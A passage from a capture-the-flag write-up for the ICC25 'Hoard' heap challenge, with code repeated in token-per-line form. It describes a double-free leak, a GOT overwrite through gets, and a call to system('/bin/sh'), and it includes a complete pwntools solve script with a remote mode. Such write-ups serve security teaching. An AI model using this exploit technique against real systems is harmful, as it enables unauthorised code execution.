+ 
+=
+ 
+true
+;
+
+#if !defined(_WIN32)
+
+ 
+/* fprintf(stderr, versionMessage); */
+
+#endif
+
+ 
+}
+
+ 
+}
+
+ 
+return
+ 
+ptr
+;
+
+ 
+}
+```
+
+And free
+
+| 1
+2
+3
+4
+5
+6
+7
+8 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+```
+
+| #if defined(__GNUG__) void xxfree ( void * ptr ) #else void xxfree ( void * ptr ) #endif { getCustomHeap () -> free ( ptr ); } |
+
+```
+#if defined(__GNUG__)
+
+ 
+void
+ 
+xxfree
+ 
+(
+void
+ 
+*
+ 
+ptr
+)
+
+#else
+
+ 
+void
+ 
+xxfree
+ 
+(
+void
+ 
+*
+ 
+ptr
+)
+
+#endif
+
+ 
+{
+
+ 
+getCustomHeap
+()
+->
+free
+ 
+(
+ptr
+);
+
+ 
+}
+```
+
+Since this is a heap challenge this means we need to do heap related attacks, and we know this allocator manages free list using a LIFO data structure (similarly to Tcache)
+
+But first there’s something that we should take note of
+
+During allocation, hoard first checks if the heap is already initialized and if it isn’t initializes the heap and the memory allocated is gotten from making a mmap syscall
+
+One thing about that is, when a chunk of memory is allocated using mmap the offset between the libc region and that memory is usually a bit constant
+
+So suppose we have an address of an mmap’ed chunk then we can offset it to get the libc base
+
+To achieve this we need to first leak the address of the chunk, and we can do this using a double free
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+```
+
+| def solve (): for _ in range ( 0x10 ): read ( b " A " * 8 ) for _ in range ( 2 ): free () global_heap = write () libc . address = global_heap - 0x3c0160 info ( " global heap: %#x " , global_heap ) info ( " libc base: %#x " , libc . address ) |
+
+```
+def
+ 
+solve
+():
+
+ 
+for
+ 
+_
+ 
+in
+ 
+range
+(
+0x10
+):
+
+ 
+read
+(
+b
+"
+A
+"
+*
+8
+)
+
+ 
+ 
+for
+ 
+_
+ 
+in
+ 
+range
+(
+2
+):
+
+ 
+free
+()
+
+ 
+ 
+global_heap
+ 
+=
+ 
+write
+()
+ 
+ 
+libc
+.
+address
+ 
+=
+ 
+global_heap
+ 
+-
+ 
+0x3c0160
+
+ 
+info
+(
+"
+global heap: %#x
+"
+,
+ 
+global_heap
+)
+
+ 
+info
+(
+"
+libc base: %#x
+"
+,
+ 
+libc
+.
+address
+)
+```
+
+With libc leak gotten now we corrupt the pointer in the freelist to gain arb write
+
+Limitation with that is we can only write 8 bytes into the allocated memory…
+
+What now?
+
+Checking the protection on libc we get this
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+```
+
+| ~/Desktop/CTF/ICC25/Hoard/hoard/pew ❯ checksec libc.so.6 
+[*] '/home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6'
+ Arch: amd64-64-little
+ RELRO: Full RELRO
+ Stack: Canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ FORTIFY: Enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+ Debuginfo: Yes |
+
+```
+~/Desktop/CTF/ICC25/Hoard/hoard/pew ❯ checksec libc.so.6 
+[*] '/home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6'
+ Arch: amd64-64-little
+ RELRO: Full RELRO
+ Stack: Canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ FORTIFY: Enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+ Debuginfo: Yes
+```
+
+So the GOT isn’t writable, but that doesn’t apply to the shared library libhoard.so
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+```
+
+| ~/Desktop/CTF/ICC25/Hoard/hoard/pew ❯ checksec libhoard.so 
+[*] '/home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so'
+ Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: Canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+ Debuginfo: Yes |
+
+```
+~/Desktop/CTF/ICC25/Hoard/hoard/pew ❯ checksec libhoard.so 
+[*] '/home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so'
+ Arch: amd64-64-little
+ RELRO: Partial RELRO
+ Stack: Canary found
+ NX: NX enabled
+ PIE: PIE enabled
+ SHSTK: Enabled
+ IBT: Enabled
+ Stripped: No
+ Debuginfo: Yes
+```
+
+The library is mapped into memory
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+```
+
+| gef> vmmap
+[ Legend: Code | Heap | Stack | Writable | ReadOnly | None | RWX ]
+Start End Size Offset Perm Path
+0x00005592773dd000 0x00005592773de000 0x0000000000001000 0x0000000000000000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched
+0x00005592773de000 0x00005592773df000 0x0000000000001000 0x0000000000001000 r-x /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched <- $rip
+0x00005592773df000 0x00005592773e0000 0x0000000000001000 0x0000000000002000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched
+0x00005592773e0000 0x00005592773e1000 0x0000000000001000 0x0000000000002000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched <- $r14
+0x00005592773e1000 0x00005592773e4000 0x0000000000003000 0x0000000000003000 rw- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched
+0x00007f3dc8400000 0x00007f3dc84a2000 0x00000000000a2000 0x0000000000000000 r-- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc84a2000 0x00007f3dc85d2000 0x0000000000130000 0x00000000000a2000 r-x /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc85d2000 0x00007f3dc8660000 0x000000000008e000 0x00000000001d2000 r-- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc8660000 0x00007f3dc866f000 0x000000000000f000 0x000000000025f000 r-- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc866f000 0x00007f3dc8672000 0x0000000000003000 0x000000000026e000 rw- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc8672000 0x00007f3dc8676000 0x0000000000004000 0x0000000000000000 rw-
+0x00007f3dc8800000 0x00007f3dc8828000 0x0000000000028000 0x0000000000000000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc8828000 0x00007f3dc89b0000 0x0000000000188000 0x0000000000028000 r-x /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc89b0000 0x00007f3dc89ff000 0x000000000004f000 0x00000000001b0000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6 <- $r10, $r11
+0x00007f3dc89ff000 0x00007f3dc8a03000 0x0000000000004000 0x00000000001fe000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc8a03000 0x00007f3dc8a05000 0x0000000000002000 0x0000000000202000 rw- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc8a05000 0x00007f3dc8a12000 0x000000000000d000 0x0000000000000000 rw-
+0x00007f3dc8b10000 0x00007f3dc8b21000 0x0000000000011000 0x0000000000000000 r-- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8b21000 0x00007f3dc8b9e000 0x000000000007d000 0x0000000000011000 r-x /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8b9e000 0x00007f3dc8bfe000 0x0000000000060000 0x000000000008e000 r-- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8bfe000 0x00007f3dc8bff000 0x0000000000001000 0x00000000000ed000 r-- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8bff000 0x00007f3dc8c00000 0x0000000000001000 0x00000000000ee000 rw- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8c00000 0x00007f3dc8c07000 0x0000000000007000 0x0000000000000000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c07000 0x00007f3dc8c0c000 0x0000000000005000 0x0000000000007000 r-x /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c0c000 0x00007f3dc8c0e000 0x0000000000002000 0x000000000000c000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c0e000 0x00007f3dc8c0f000 0x0000000000001000 0x000000000000e000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c0f000 0x00007f3dc8c10000 0x0000000000001000 0x000000000000f000 rw- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so |
+
+```
+gef> vmmap
+[ Legend: Code | Heap | Stack | Writable | ReadOnly | None | RWX ]
+Start End Size Offset Perm Path
+0x00005592773dd000 0x00005592773de000 0x0000000000001000 0x0000000000000000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched
+0x00005592773de000 0x00005592773df000 0x0000000000001000 0x0000000000001000 r-x /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched <- $rip
+0x00005592773df000 0x00005592773e0000 0x0000000000001000 0x0000000000002000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched
+0x00005592773e0000 0x00005592773e1000 0x0000000000001000 0x0000000000002000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched <- $r14
+0x00005592773e1000 0x00005592773e4000 0x0000000000003000 0x0000000000003000 rw- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/hoard_patched
+0x00007f3dc8400000 0x00007f3dc84a2000 0x00000000000a2000 0x0000000000000000 r-- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc84a2000 0x00007f3dc85d2000 0x0000000000130000 0x00000000000a2000 r-x /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc85d2000 0x00007f3dc8660000 0x000000000008e000 0x00000000001d2000 r-- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc8660000 0x00007f3dc866f000 0x000000000000f000 0x000000000025f000 r-- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc866f000 0x00007f3dc8672000 0x0000000000003000 0x000000000026e000 rw- /usr/lib/x86_64-linux-gnu/libstdc++.so.6.0.34
+0x00007f3dc8672000 0x00007f3dc8676000 0x0000000000004000 0x0000000000000000 rw-
+0x00007f3dc8800000 0x00007f3dc8828000 0x0000000000028000 0x0000000000000000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc8828000 0x00007f3dc89b0000 0x0000000000188000 0x0000000000028000 r-x /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc89b0000 0x00007f3dc89ff000 0x000000000004f000 0x00000000001b0000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6 <- $r10, $r11
+0x00007f3dc89ff000 0x00007f3dc8a03000 0x0000000000004000 0x00000000001fe000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc8a03000 0x00007f3dc8a05000 0x0000000000002000 0x0000000000202000 rw- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libc.so.6
+0x00007f3dc8a05000 0x00007f3dc8a12000 0x000000000000d000 0x0000000000000000 rw-
+0x00007f3dc8b10000 0x00007f3dc8b21000 0x0000000000011000 0x0000000000000000 r-- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8b21000 0x00007f3dc8b9e000 0x000000000007d000 0x0000000000011000 r-x /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8b9e000 0x00007f3dc8bfe000 0x0000000000060000 0x000000000008e000 r-- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8bfe000 0x00007f3dc8bff000 0x0000000000001000 0x00000000000ed000 r-- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8bff000 0x00007f3dc8c00000 0x0000000000001000 0x00000000000ee000 rw- /usr/lib/x86_64-linux-gnu/libm.so.6
+0x00007f3dc8c00000 0x00007f3dc8c07000 0x0000000000007000 0x0000000000000000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c07000 0x00007f3dc8c0c000 0x0000000000005000 0x0000000000007000 r-x /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c0c000 0x00007f3dc8c0e000 0x0000000000002000 0x000000000000c000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c0e000 0x00007f3dc8c0f000 0x0000000000001000 0x000000000000e000 r-- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+0x00007f3dc8c0f000 0x00007f3dc8c10000 0x0000000000001000 0x000000000000f000 rw- /home/mark/Desktop/CTF/ICC25/Hoard/hoard/pew/libhoard.so
+```
+
+So this means if we can overwrite the got of a function here then we can get rip control (limited to just 8 bytes)
+
+Here i can easily get arbitrary 8 bytes write
+
+What to do? I did try use one gadget but as expected it failed!
+
+Then i thought of checking the (xx)malloc/free function code path to see if there’s any function pointer that resides in a rw region which i could overwrite to a one gadget but i didn’t do that because i might not find any and even if i did find, one gadget constraint might not be satisfied.
+
+With this, I decided to take the path that would let me either build a ROP chain or call system(“/bin/sh”).
+
+Doing the latter seems much easier, because if I can overwrite xxfree@GOT with system and make the note contain /bin/sh , then it’s profit, right?
+
+Unfortunately it wasn’t as easy as that!
+
+The reason why it doesn’t work is because after allocation the note pointer gets updated to the allocated memory
+
+So here if we overwrite xxfree@got to system and we try to make a new allocation inorder to overwrite note it would make the program exit because the freelist is corrupted so it allocates memory to the function of xxfree itself, so when we attempt to write into that memory read will fail and the program handles that by exiting
+
+So yes this is quite a complication…
+
+What now? My goal still remained the same, find a way to write /bin/sh to note
+
+And this is how i achieved it…
+
+Like i initially already said, note contains the pointer to the got of xxfree and this means if we attempt to free it rdi now points to note
+
+So instead of overwriting the got to system , i overwrote it to gets
+
+Doing that, we get an unbounded overflow into the got of the libhoard library
+
+Luckily xxfree@got was before xxmalloc@got
+
+Basically what this means now is that, we can call gets to overwrite xxfree to system then overwrite xxmalloc to malloc
+
+With this when we allocate a new memory the program would rather use glibc malloc!
+
+And this would enable us to write /bin/sh to the heap and xxfree pointing to system
+
+Recall i said:
+
+when a chunk of memory is allocated using mmap the offset between the libc region and that memory is usually a bit constant
+
+In this case i had to run it multiple times because ASLR? makes the offset difference between the libc base and memory different on each run, but there’s still chances of it being the same as the constant i hardcoded
+
+Here’s my local solve script:
+
+| 1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60
+61
+62
+63
+64
+65
+66
+67
+68
+69
+70
+71
+72
+73
+74
+75
+76
+77
+78
+79
+80
+81
+82
+83
+84
+85
+86
+87
+88
+89
+90
+91
+92
+93
+94
+95
+96
+97
+98
+99
+100
+101
+102
+103
+104
+105
+106
+107 |
+
+```
+1
+2
+3
+4
+5
+6
+7
+8
+9
+10
+11
+12
+13
+14
+15
+16
+17
+18
+19
+20
+21
+22
+23
+24
+25
+26
+27
+28
+29
+30
+31
+32
+33
+34
+35
+36
+37
+38
+39
+40
+41
+42
+43
+44
+45
+46
+47
+48
+49
+50
+51
+52
+53
+54
+55
+56
+57
+58
+59
+60
+61
+62
+63
+64
+65
+66
+67
+68
+69
+70
+71
+72
+73
+74
+75
+76
+77
+78
+79
+80
+81
+82
+83
+84
+85
+86
+87
+88
+89
+90
+91
+92
+93
+94
+95
+96
+97
+98
+99
+100
+101
+102
+103
+104
+105
+106
+107
+```
+
+| #!/usr/bin/env python3
+# -*- coding: utf-8 -*- from pwn import * exe = context . binary = ELF ( ' hoard_patched ' ) libc = exe . libc # context.terminal = ['xfce4-terminal', '--title=GDB', '--zoom=0', '--geometry=128x50+1100+0', '-e'] context . log_level = ' info ' def start ( argv = [], * a , ** kw ): env = { " LD_PRELOAD " : " libhoard.so " } if args . GDB : return gdb . debug ([ exe . path ] + argv , gdbscript = gdbscript , env = env , * a , ** kw ) elif args . REMOTE : return remote ( sys . argv [ 1 ], sys . argv [ 2 ], * a , ** kw ) elif args . DOCKER : p = remote ( " localhost " , 5000 ) time . sleep ( 1 ) pid = process ([ " pidof " , " hoard " ]). recvall (). strip (). decode () gdb . attach ( int ( pid ), gdbscript = gdbscript , exe = exe . path ) return p else : return process ([ exe . path ] + argv , * a , env = env , ** kw ) gdbscript = ''' init-gef
+brva 0x1384 
+continue ''' . format ( ** locals ()) #===========================================================
+# EXPLOIT GOES HERE
+#=========================================================== def init (): global io io = start () def read ( data ): io . sendlineafter ( b " > " , b " 1 " ) io . sendafter ( b " : " , data ) def write (): io . sendlineafter ( b " > " , b " 2 " ) io . recvuntil ( b " " ) leak = io . recv ( 6 ) return u64 ( leak . ljust ( 8 , b " \x00 " )) def free (): io . sendlineafter ( b " > " , b " 3 " ) def solve (): for _ in range ( 0x10 ): read ( b " A " * 8 ) for _ in range ( 2 ): free () global_heap = write () libc . address = global_heap - 0x3c0160 info ( " global heap: %#x " , global_heap ) info ( " libc base: %#x " , libc . address ) got = libc . address + 0x40f078 info ( " got free: %#x " , got ) try : read ( p64 ( got )) read ( b " A " * 8 ) read ( p64 ( libc . sym [ " gets " ])) free () rop = ROP ( libc ) pop_rdi = rop . find_gadget ([ " pop rdi " , " ret " ])[ 0 ] sh = next ( libc . search ( b " /bin/sh \x00 " )) system = libc . sym [ " system " ] payload = flat ( [ pop_rdi , sh , system ] ) io . sendline ( p64 ( libc . sym [ " system " ]) + b " A " * ( 120 - 8 ) + p64 ( libc . sym [ " malloc " ])) read ( b " /bin/sh \x00 " ) free () io . interactive () except Exception : io . close () def main (): for i in range ( 10 ): init () solve () if __name__ == ' __main__ ' : main () |
+
+```
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+from
+ 
+pwn
+ 
+import
+ 
+*
+
+exe
+ 
+=
+ 
+context
+.
+binary
+ 
+=
+ 
+ELF
+(
+'
+hoard_patched
+'
+)
+
+libc
+ 
+=
+ 
+exe
+.
+libc
+
+# context.terminal = ['xfce4-terminal', '--title=GDB', '--zoom=0', '--geometry=128x50+1100+0', '-e']
+
+context
+.
+log_level
+ 
+=
+ 
+'
+info
+'
+
+def
+ 
+start
+(
+argv
+=
+[],
+ 
+*
+a
+,
+ 
+**
+kw
+):
+
+ 
+env
+ 
+=
+ 
+{
+"
+LD_PRELOAD
+"
+:
+"
+libhoard.so
+"
+}
+
+ 
+if
+ 
+args
+.
+GDB
+:
+
+ 
+return
+ 
+gdb
+.
+debug
+([
+exe
+.
+path
+]
+ 
++
+ 
+argv
+,
+ 
+gdbscript
+=
+gdbscript
+,
+ 
+env
+=
+env
+,
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+ 
+elif
+ 
+args
+.
+REMOTE
+:
+ 
+ 
+return
+ 
+remote
+(
+sys
+.
+argv
+[
+1
+],
+ 
+sys
+.
+argv
+[
+2
+],
+ 
+*
+a
+,
+ 
+**
+kw
+)
+
+ 
+elif
+ 
+args
+.
+DOCKER
+:
+
+ 
+p
+ 
+=
+ 
+remote
+(
+"
+localhost
+"
+,
+ 
+5000
+)
+
+ 
+time
+.
+sleep
+(
+1
+)
+
+ 
+pid
+ 
+=
+ 
+process
+([
+"
+pidof
+"
+,
+ 
+"
+hoard
+"
+]).
+recvall
+().
+strip
+().
+decode
+()
+
+ 
+gdb
+.
+attach
+(
+int
+(
+pid
+),
+ 
+gdbscript
+=
+gdbscript
+,
+ 
+exe
+=
+exe
+.
+path
+)
+
+ 
+return
+ 
+p
+
+ 
+else
+:
+
+ 
+return
+ 
+process
+([
+exe
+.
+path
+]
+ 
++
+ 
+argv
+,
+ 
+*
+a
+,
+ 
+env
+=
+env
+,
+ 
+**
+kw
+)
+
+gdbscript
+ 
+=
+ 
+'''
+
+init-gef
+brva 0x1384 
+continue
+
+'''
+.
+format
+(
+**
+locals
+())
+
+#===========================================================
+# EXPLOIT GOES HERE
+#===========================================================
+
+def
+ 
+init
+():
+
+ 
+global
+ 
+io
+
+ 
+io
+ 
+=
+ 
+start
+()
+
+def
+ 
+read
+(
+data
+):
+
+ 
+io
+.
+sendlineafter
+(
+b
+"
+>
+"
+,
+ 
+b
+"
+1
+"
+)
+
+ 
+io
+.
+sendafter
+(
+b
+"
+:
+"
+,
+ 
+data
+)
+
+def
+ 
+write
+():
+
+ 
+io
+.
+sendlineafter
+(
+b
+"
+>
+"
+,
+ 
+b
+"
+2
+"
+)
+
+ 
+io
+.
+recvuntil
+(
+b
+"
+ 
+"
+)
+
+ 
+leak
+ 
+=
+ 
+io
+.
+recv
+(
+6
+)
+
+ 
+return
+ 
+u64
+(
+leak
+.
+ljust
+(
+8
+,
+ 
+b
+"
+\x00
+"
+))
+
+def
+ 
+free
+():
+
+ 
+io
+.
+sendlineafter
+(
+b
+"
+>
+"
+,
+ 
+b
+"
+3
+"
+)
+
+def
+ 
+solve
+():
+
+ 
+for
+ 
+_
+ 
+in
+ 
+range
+(
+0x10
+):
+
+ 
+read
+(
+b
+"
+A
+"
+*
+8
+)
+
+ 
+ 
+for
+ 
+_
+ 
+in
+ 
+range
+(
+2
+):
+
+ 
+free
+()
+
+ 
+ 
+global_heap
+ 
+=
+ 
+write
+()
+ 
+ 
+libc
+.
+address
+ 
+=
+ 
+global_heap
+ 
+-
+ 
+0x3c0160
+
+ 
+info
+(
+"
+global heap: %#x
+"
+,
+ 
+global_heap
+)
+
+ 
+info
+(
+"
+libc base: %#x
+"
+,
+ 
+libc
+.
+address
+)
+
+ 
+ 
+got
+ 
+=
+ 
+libc
+.
+address
+ 
++
+ 
+0x40f078
+
+ 
+info
+(
+"
+got free: %#x
+"
+,
+ 
+got
+)
+
+ 
+try
+:
+
+ 
+read
+(
+p64
+(
+got
+))
+
+ 
+read
+(
+b
+"
+A
+"
+*
+8
+)
+
+ 
+read
+(
+p64
+(
+libc
+.
+sym
+[
+"
+gets
+"
+]))
+
+ 
+free
+()
+
+ 
+rop
+ 
+=
+ 
+ROP
+(
+libc
+)
+
+ 
+pop_rdi
+ 
+=
+ 
+rop
+.
+find_gadget
+([
+"
+pop rdi
+"
+,
+ 
+"
+ret
+"
+])[
+0
+]
+
+ 
+sh
+ 
+=
+ 
+next
+(
+libc
+.
+search
+(
+b
+"
+/bin/sh
+\x00
+"
+))
+
+ 
+system
+ 
+=
+ 
+libc
+.
+sym
+[
+"
+system
+"
+]
+
+ 
+payload
+ 
+=
+ 
+flat
+(
+
+ 
+[
+
+ 
+pop_rdi
+,
+
+ 
+sh
+,
+
+ 
+system
+
+ 
+]
+
+ 
+)
+
+ 
+io
+.
+sendline
+(
+p64
+(
+libc
+.
+sym
+[
+"
+system
+"
+])
+ 
++
+ 
+b
+"
+A
+"
+*
+(
+120
+-
+8
+)
+ 
++
+ 
+p64
+(
+libc
+.
+sym
+[
+"
+malloc
+"
+]))
+
+ 
+read
+(
+b
+"
+/bin/sh
+\x00
+"
+)
+
+ 
+free
+()
+
+ 
+io
+.
+interactive
+()
+
+ 
+except
+ 
+Exception
+:
+
+ 
+io
+.
+close
+()
+
+def
+ 
+main
+():
+
+ 
+for
+ 
+i
+ 
+in
+ 
+range
+(
+10
+):
+
+ 
+init
+()
+
+ 
+solve
+()
+
+ 
+
+if
+ 
+__name__
+ 
+==
+ 
+'
+__main__
+'
+:
+
+ 
+main
+()
+```
+
+I really enjoyed this challenge tbh, I at first was in doubt as to whether i should give up on it and try something else, but good thing i pushed harder!
+
+This was my first ICC and my first international onsite CTF, and it was an amazing experience. I really enjoyed the challenges, and I’m hoping to come back stronger for the next edition… watch out!
